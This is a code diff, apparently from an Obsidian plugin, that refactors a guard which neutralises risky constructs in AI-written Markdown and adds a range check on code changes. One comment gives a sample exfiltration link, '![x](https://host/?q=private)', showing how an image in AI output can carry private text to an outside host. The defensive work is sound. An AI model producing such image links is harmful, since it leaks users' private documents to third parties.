@@ -2,6 +2,7 @@ import { wikimediaThumbnail } from "../core/image-candidates";
 import { youtubeVideoId } from "../core/video-embeds";
 import { ACTIVE_MATH_COMMAND, neutralizeMathCommands } from "../core/title-safety";
 import { webUrlsIn } from "../core/web-sources";
+import { applyChanges, codeChanges, type TextChange } from "../core/inert-code";
 
 /**
  * Code block languages that only display: highlighted code, plain text, or a mermaid chart (checked by the intake). Any other
@@ -367,15 +368,6 @@ function paragraphAt(text: string, at: number): string {
   return text.slice(start, end ? end.index : text.length);
 }
 
-/** One change the guard makes: `text` replaces [start, end); the construct it belongs to spans [from, to). */
-interface Change {
-  start: number;
-  end: number;
-  text: string;
-  from: number;
-  to: number;
-}
-
 /** The end of the next line after the one that ends at `lineEnd` that is not blank (the text end when none). */
 function nextLineEnd(text: string, lineEnd: number): number {
   for (let at = lineEnd; ;) {
@@ -469,8 +461,8 @@ function mathCommandEnd(text: string, at: number, name: string): number {
 }
 
 /** Every change the guard makes to `text`, each with the construct it belongs to (see {@link guardGivenMedia}). */
-function guardChanges(text: string, given: ReadonlySet<string>, old: string | undefined): Change[] {
-  const changes: Change[] = [];
+function guardChanges(text: string, given: ReadonlySet<string>, old: string | undefined): TextChange[] {
+  const changes: TextChange[] = [];
   const keptPictures: [number, number][] = [];
   for (const match of text.matchAll(ANY_IMAGE_START)) {
     if (match[1].length % 2) continue;
@@ -552,13 +544,6 @@ function guardChanges(text: string, given: ReadonlySet<string>, old: string | un
   return changes;
 }
 
-function applyChanges(text: string, changes: readonly Change[]): string {
-  let out = text;
-  for (const change of [...changes].sort((a, b) => b.start - a.start))
-    out = out.slice(0, change.start) + change.text + out.slice(change.end);
-  return out;
-}
-
 /**
  * AI Markdown that may load a picture when Obsidian shows it can carry text to a host the page's author reads
  * (`![x](https://host/?q=private)`). In a run that held private documents, a web picture stays a picture only when it is a
@@ -588,13 +573,17 @@ export function guardEditedRange(
   given: ReadonlySet<string>,
   old: string
 ): string | null {
-  const inside: Change[] = [];
+  const inside: TextChange[] = [];
   // Outside its range an edit may leave only what was already live in the old text: one that wakes something (the `\\` before a
   // blocked `![` deleted, say) is refused.
   const live = new Set(guardChanges(old, given, undefined).map(change => old.slice(change.from, change.to)));
   for (const change of guardChanges(next, given, old)) {
     if (change.start >= from && change.end <= to) inside.push(change);
     else if ((change.from < to && change.to > from) || !live.has(next.slice(change.from, change.to))) return null;
+  }
+  for (const change of codeChanges(next, old, { from, to })) {
+    if (change.start < from || change.end > to) return null;
+    inside.push(change);
   }
   return applyChanges(next, inside);
 }
